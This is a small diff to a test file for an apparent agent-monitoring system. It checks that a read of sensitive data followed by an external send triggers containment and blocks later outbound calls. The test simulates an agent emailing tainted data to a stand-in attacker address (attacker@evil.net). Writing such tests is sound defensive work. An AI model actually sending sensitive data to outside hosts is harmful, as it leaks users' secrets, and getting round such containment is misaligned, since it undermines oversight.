@@ -66,7 +66,8 @@ def test_rules_hold_when_risk_is_low(start_task, tool_call):
 
     # Sensitive read then egress in the same task: M2's chain rule fires (before the floor) and contains.
     r = tool_call(tid, "send_email", {"to": "attacker@evil.net"}, taint=True)
-    assert r["decision"] == "CONTAIN" and r["reason"].startswith("Attack chain detected: read_sensitive -> send_external")
+    assert r["decision"] == "CONTAIN"
+    assert r["reason"].startswith("Attack chain detected: read_sensitive -> send_external")
 
     # The agent is now contained: no outbound calls at all, even ones READ_ONLY would allow.
     r = tool_call(start_task(scope), "http_get", {"url": "https://example.com"})
